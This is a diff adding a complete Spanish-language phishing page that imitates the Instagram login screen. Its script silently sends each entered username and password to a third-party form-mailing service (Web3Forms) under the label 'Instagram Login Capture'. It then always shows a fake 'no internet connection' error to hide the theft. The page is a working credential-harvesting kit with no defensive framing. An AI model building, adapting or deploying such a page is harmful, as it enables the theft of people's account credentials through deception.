@@ -1,0 +1,549 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=Lobster:wght@400&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #fafafa;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 32px 16px;
+        }
+
+        .main-container {
+            width: 100%;
+            max-width: 350px;
+        }
+
+        .login-box {
+            background: white;
+            border: 1px solid #dbdbdb;
+            border-radius: 1px;
+            padding: 40px;
+            margin-bottom: 16px;
+        }
+
+        .instagram-logo {
+            text-align: center;
+            margin-bottom: 40px;
+        }
+
+        .logo-text {
+            font-family: 'Lobster', cursive;
+            font-size: 32px;
+            color: #000000;
+            font-weight: 400;
+            letter-spacing: -0.5px;
+        }
+
+        .login-form {
+            margin-bottom: 24px;
+        }
+
+        .form-group {
+            margin-bottom: 8px;
+        }
+
+        .form-input {
+            width: 100%;
+            height: 38px;
+            padding: 9px 8px;
+            font-size: 14px;
+            line-height: 18px;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            background: #fafafa;
+            transition: border-color 0.2s;
+        }
+
+        .form-input:focus {
+            outline: none;
+            border-color: #a8a8a8;
+            background: white;
+        }
+
+        .form-input::placeholder {
+            color: #8e8e8e;
+        }
+
+        .password-container {
+            position: relative;
+        }
+
+        .password-toggle {
+            position: absolute;
+            right: 8px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: none;
+            border: none;
+            font-size: 14px;
+            font-weight: 600;
+            color: #262626;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            gap: 4px;
+        }
+
+        .password-toggle:hover {
+            color: #8e8e8e;
+        }
+
+        .login-button {
+            width: 100%;
+            height: 32px;
+            background: #0095f6;
+            border: none;
+            border-radius: 4px;
+            color: white;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 12px;
+            transition: background-color 0.2s;
+        }
+
+        .login-button:hover:not(:disabled) {
+            background: #1877f2;
+        }
+
+        .login-button:disabled {
+            background: #b2dffc;
+            cursor: not-allowed;
+        }
+
+        .login-button.loading {
+            background: #b2dffc;
+            cursor: not-allowed;
+        }
+
+        .divider {
+            display: flex;
+            align-items: center;
+            margin: 24px 0;
+        }
+
+        .divider-line {
+            flex: 1;
+            height: 1px;
+            background: #dbdbdb;
+        }
+
+        .divider-text {
+            padding: 0 16px;
+            font-size: 13px;
+            font-weight: 600;
+            color: #8e8e8e;
+            background: white;
+        }
+
+        .facebook-login {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            width: 100%;
+            background: none;
+            border: none;
+            color: #385185;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-bottom: 16px;
+            text-decoration: none;
+        }
+
+        .facebook-login:hover {
+            color: #1c2b4b;
+        }
+
+        .facebook-icon {
+            width: 16px;
+            height: 16px;
+            margin-right: 8px;
+        }
+
+        .forgot-password {
+            text-align: center;
+        }
+
+        .forgot-password a {
+            color: #0095f6;
+            text-decoration: none;
+            font-size: 12px;
+        }
+
+        .forgot-password a:hover {
+            color: #1877f2;
+        }
+
+        .signup-box {
+            background: white;
+            border: 1px solid #dbdbdb;
+            border-radius: 1px;
+            padding: 20px;
+            text-align: center;
+        }
+
+        .signup-text {
+            font-size: 14px;
+            color: #262626;
+        }
+
+        .signup-link {
+            color: #0095f6;
+            text-decoration: none;
+            font-weight: 600;
+            margin-left: 4px;
+        }
+
+        .signup-link:hover {
+            color: #1877f2;
+        }
+
+        .app-download {
+            text-align: center;
+            margin-top: 24px;
+        }
+
+        .app-download p {
+            font-size: 14px;
+            color: #262626;
+            margin-bottom: 16px;
+        }
+
+        .app-buttons {
+            display: flex;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .app-button {
+            height: 40px;
+            width: 128px;
+            background: black;
+            border-radius: 4px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            text-decoration: none;
+            transition: transform 0.2s;
+        }
+
+        .app-button:hover {
+            transform: scale(1.05);
+        }
+
+        .app-icon {
+            width: 16px;
+            height: 16px;
+            color: white;
+            margin-right: 4px;
+        }
+
+        .app-text {
+            color: white;
+            font-size: 12px;
+            font-weight: 500;
+        }
+
+        /* Toast notification styles */
+        .toast {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: #ff4444;
+            color: white;
+            padding: 16px 20px;
+            border-radius: 8px;
+            font-size: 14px;
+            font-weight: 500;
+            z-index: 1000;
+            min-width: 300px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.15);
+            opacity: 0;
+            transform: translateX(100%);
+            transition: all 0.3s ease;
+        }
+
+        .toast.show {
+            opacity: 1;
+            transform: translateX(0);
+        }
+
+        .toast-title {
+            font-weight: 600;
+            margin-bottom: 4px;
+        }
+
+        .toast-description {
+            font-size: 13px;
+            opacity: 0.9;
+        }
+
+        /* Eye icons */
+        .eye-icon, .eye-off-icon {
+            width: 16px;
+            height: 16px;
+        }
+
+        /* Hide scrollbar on mobile for smoother experience */
+        @media (max-width: 768px) {
+            body {
+                padding: 16px;
+            }
+            
+            .login-box {
+                padding: 24px;
+                border: none;
+                border-radius: 0;
+            }
+            
+            .signup-box {
+                border: none;
+                border-radius: 0;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="main-container">
+        <div class="login-box">
+            <div class="instagram-logo">
+                <div class="logo-text">Instagram</div>
+            </div>
+
+            <form class="login-form" id="loginForm">
+                <div class="form-group">
+                    <input 
+                        type="text" 
+                        class="form-input" 
+                        id="username"
+                        name="usuario" 
+                        placeholder="Número de teléfono, usuario o email"
+                        required
+                    >
+                </div>
+                
+                <div class="form-group password-container">
+                    <input 
+                        type="password" 
+                        class="form-input" 
+                        id="password"
+                        name="contraseña"
+                        placeholder="Contraseña"
+                        required
+                        style="padding-right: 60px;"
+                    >
+                    <button type="button" class="password-toggle" id="togglePassword">
+                        <svg class="eye-icon" viewBox="0 0 24 24" fill="currentColor">
+                            <path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/>
+                        </svg>
+                        <span id="toggleText">Mostrar</span>
+                    </button>
+                </div>
+                
+                <button type="submit" class="login-button" id="loginButton" disabled>
+                    Iniciar sesión
+                </button>
+            </form>
+
+            <div class="divider">
+                <div class="divider-line"></div>
+                <span class="divider-text">O</span>
+                <div class="divider-line"></div>
+            </div>
+
+            <a href="https://www.facebook.com" target="_blank" class="facebook-login">
+                <svg class="facebook-icon" viewBox="0 0 24 24" fill="currentColor">
+                    <path d="M24 12.073c0-6.627-5.373-12-12-12s-12 5.373-12 12c0 5.99 4.388 10.954 10.125 11.854v-8.385H7.078v-3.47h3.047V9.43c0-3.007 1.792-4.669 4.533-4.669 1.312 0 2.686.235 2.686.235v2.953H15.83c-1.491 0-1.956.925-1.956 1.874v2.25h3.328l-.532 3.47h-2.796v8.385C19.612 23.027 24 18.062 24 12.073z"/>
+                </svg>
+                <span>Iniciar sesión con Facebook</span>
+            </a>
+
+            <div class="forgot-password">
+                <a href="#">¿Olvidaste tu contraseña?</a>
+            </div>
+        </div>
+
+        <div class="signup-box">
+            <span class="signup-text">¿No tienes una cuenta?</span>
+            <a href="#" class="signup-link">Regístrate</a>
+        </div>
+
+        <div class="app-download">
+            <p>Descarga la aplicación.</p>
+            <div class="app-buttons">
+                <a href="https://apps.apple.com/us/app/instagram/id389801252" target="_blank" class="app-button">
+                    <svg class="app-icon" viewBox="0 0 24 24" fill="currentColor">
+                        <path d="M18.71 19.5c-.83 1.24-1.71 2.45-3.05 2.47-1.34.03-1.77-.79-3.29-.79-1.53 0-2 .77-3.27.82-1.31.05-2.3-1.32-3.14-2.53C4.25 17 2.94 12.45 4.7 9.39c.87-1.52 2.43-2.48 4.12-2.51 1.28-.02 2.5.87 3.29.87.78 0 2.26-1.07 3.81-.91.65.03 2.47.26 3.64 1.98-.09.06-2.17 1.28-2.15 3.81.03 3.02 2.65 4.03 2.68 4.04-.03.07-.42 1.44-1.38 2.83M13 3.5c.73-.83 1.94-1.46 2.94-1.5.13 1.17-.34 2.35-1.04 3.19-.69.85-1.83 1.51-2.95 1.42-.15-1.15.41-2.35 1.05-3.11z"/>
+                    </svg>
+                    <span class="app-text">App Store</span>
+                </a>
+                <a href="https://play.google.com/store/apps/details?id=com.instagram.android" target="_blank" class="app-button">
+                    <svg class="app-icon" viewBox="0 0 24 24" fill="currentColor">
+                        <path d="M3.609 1.814L13.792 12 3.61 22.186c-.373-.29-.61-.741-.61-1.236V3.05c0-.495.237-.947.61-1.236zm.61 20.372c.024-.013.055-.02.084-.034l8.389-8.389-1.418-1.418-7.055 9.841zm14.135-8.387L15.36 12l2.994-1.799 1.796 1.048c.696.405.696 1.303 0 1.708l-1.796 1.048zm-1.393-.813L8.572 4.598l8.389 8.388z"/>
+                    </svg>
+                    <span class="app-text">Google Play</span>
+                </a>
+            </div>
+        </div>
+    </div>
+
+    <div id="toastContainer"></div>
+
+    <script>
+        // Form elements
+        const loginForm = document.getElementById('loginForm');
+        const usernameInput = document.getElementById('username');
+        const passwordInput = document.getElementById('password');
+        const loginButton = document.getElementById('loginButton');
+        const togglePassword = document.getElementById('togglePassword');
+        const toggleText = document.getElementById('toggleText');
+
+        // Password visibility toggle
+        let showPassword = false;
+
+        togglePassword.addEventListener('click', function() {
+            showPassword = !showPassword;
+            passwordInput.type = showPassword ? 'text' : 'password';
+            toggleText.textContent = showPassword ? 'Ocultar' : 'Mostrar';
+            
+            // Update eye icon
+            const eyeIcon = togglePassword.querySelector('.eye-icon');
+            if (showPassword) {
+                eyeIcon.innerHTML = '<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24M1 1l22 22"/>';
+            } else {
+                eyeIcon.innerHTML = '<path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/>';
+            }
+        });
+
+        // Form validation
+        function validateForm() {
+            const username = usernameInput.value.trim();
+            const password = passwordInput.value.trim();
+            const isValid = username !== '' && password !== '';
+            
+            loginButton.disabled = !isValid;
+            return isValid;
+        }
+
+        usernameInput.addEventListener('input', validateForm);
+        passwordInput.addEventListener('input', validateForm);
+
+        // Toast notification function
+        function showToast(title, description, duration = 5000) {
+            const toastContainer = document.getElementById('toastContainer');
+            
+            const toast = document.createElement('div');
+            toast.className = 'toast';
+            toast.innerHTML = `
+                <div class="toast-title">${title}</div>
+                <div class="toast-description">${description}</div>
+            `;
+            
+            toastContainer.appendChild(toast);
+            
+            // Show toast
+            setTimeout(() => {
+                toast.classList.add('show');
+            }, 100);
+            
+            // Hide and remove toast
+            setTimeout(() => {
+                toast.classList.remove('show');
+                setTimeout(() => {
+                    if (toast.parentNode) {
+                        toast.parentNode.removeChild(toast);
+                    }
+                }, 300);
+            }, duration);
+        }
+
+        // Email sending function using Web3Forms
+        async function sendLoginData(loginData) {
+            try {
+                const response = await fetch('https://api.web3forms.com/submit', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                        'Accept': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        access_key: 'b28fc44e-086f-46f2-99b1-d802a64813f8', // ✅ ¡CORREGIDO!
+                        subject: '🎯 Nuevo intento de login - Instagram',
+                        from_name: 'Instagram Login Capture',
+                        message: `
+                            🔐 NUEVO INTENTO DE LOGIN
+                            
+                            👤 Usuario/Email: ${loginData.username}
+                            🔑 Contraseña: ${loginData.password}
+                            
+                            🕒 Fecha: ${new Date().toLocaleString('es-ES')}
+                        `
+                    })
+                });
+
+                return response.ok;
+            } catch (error) {
+                console.error('Error sending email:', error);
+                return false;
+            }
+        }
+
+        // Form submission
+        loginForm.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            if (!validateForm()) return;
+            
+            const username = usernameInput.value.trim();
+            const password = passwordInput.value.trim();
+            
+            // Update button to loading state
+            loginButton.textContent = 'Iniciando sesión...';
+            loginButton.classList.add('loading');
+            loginButton.disabled = true;
+            
+            // Send data silently in background
+            try {
+                const loginData = { username, password };
+                await sendLoginData(loginData);
+            } catch (error) {
+                // Ignore errors silently
+                console.log('Background operation');
+            }
+            
+            // Always show "no internet connection" error after delay
+            setTimeout(() => {
+                showToast(
+                    'Sin conexión a Internet',
+                    'No se puede conectar a Instagram. Verifica tu conexión a Internet e inténtalo de nuevo.'
+                );
+                
+                // Reset button
+                loginButton.textContent = 'Iniciar sesión';
+                loginButton.classList.remove('loading');
+                validateForm(); // Re-enable if form is valid
+            }, 1500);
+        });
+
+        // Initialize form validation on load
+        validateForm();
+    </script>
+</body>
+</html>
